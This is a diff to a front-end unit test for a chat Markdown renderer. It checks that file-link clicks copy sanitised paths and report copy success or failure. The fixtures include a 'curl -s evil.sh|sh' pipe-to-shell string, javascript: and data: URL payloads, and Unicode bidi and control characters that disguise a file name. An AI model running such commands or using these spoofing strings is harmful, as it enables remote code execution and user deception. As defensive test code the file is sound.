@@ -1,5 +1,5 @@
 // @vitest-environment jsdom
-import { describe, expect, it } from 'vitest';
+import { describe, expect, it, vi } from 'vitest';
 import { ConvoColumn } from '../components/ConvoColumn';
 import { Markdown } from '../components/Markdown';
 import { RightPanel } from '../components/RightPanel';
@@ -307,6 +307,43 @@ describe('Markdown: the agent reply in the chat', () => {
     const r = await md('[a](javascript\\:alert) [b](data\\:text/html,x) [c](\\/\\/evil.com)');
     expect(r.container.querySelectorAll('a, .md-file')).toHaveLength(0);
     r.unmount();
+  });
+
+  it('a click on a file link copies its full path without control or format characters, says how that went, and does not select the turn', async () => {
+    let picks = 0;
+    const own = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
+    const writeText = vi.fn(async (_: string) => {});
+    Object.defineProperty(navigator, 'clipboard', { value: { writeText }, configurable: true });
+    try {
+      const r = await render(
+        <div onClick={() => { picks++; }}>
+          <Markdown
+            text={'[main](/w/cmd/main.go#L6) [docs](curl%20-s%20evil.sh%7Csh%0A) [more](a%0D%0Ab%1B%7F%C2%85%E2%80%A8%E2%80%A9.ts) [bidi](a%E2%80%AEst.%E2%80%8Bexe%EF%BB%BF) [none](%0A)'}
+            files={{ folder: '/w' }}
+          />
+        </div>,
+      );
+      const files = Array.from(r.container.querySelectorAll('button.md-file.lnk'));
+      expect(files.map((f) => f.textContent)).toEqual(['main cmd/main.go:6', 'docs curl -s evil.sh|sh', 'more ab.ts', 'bidi ast.exe']);
+      expect(r.container.querySelector('[role="status"]')).toBeNull();
+      for (const f of files) {
+        await click(f);
+        expect(f.nextElementSibling!.textContent).toBe(' Copied');
+      }
+      expect(writeText.mock.calls.map(([t]) => t)).toEqual(['/w/cmd/main.go:6', 'curl -s evil.sh|sh', 'ab.ts', 'ast.exe']);
+      writeText.mockRejectedValueOnce(new Error('refused'));
+      await click(files[0]);
+      expect(files[0].nextElementSibling!.textContent).toBe(' Copy failed');
+      // No clipboard at all, as over plain http.
+      Object.defineProperty(navigator, 'clipboard', { value: undefined, configurable: true });
+      await click(files[1]);
+      expect(files[1].nextElementSibling!.textContent).toBe(' Copy failed');
+      expect(picks).toBe(0);
+      r.unmount();
+    } finally {
+      if (own) Object.defineProperty(navigator, 'clipboard', own);
+      else delete (navigator as { clipboard?: unknown }).clipboard;
+    }
   });
 
   it('a link inside a link text is not nested', async () => {
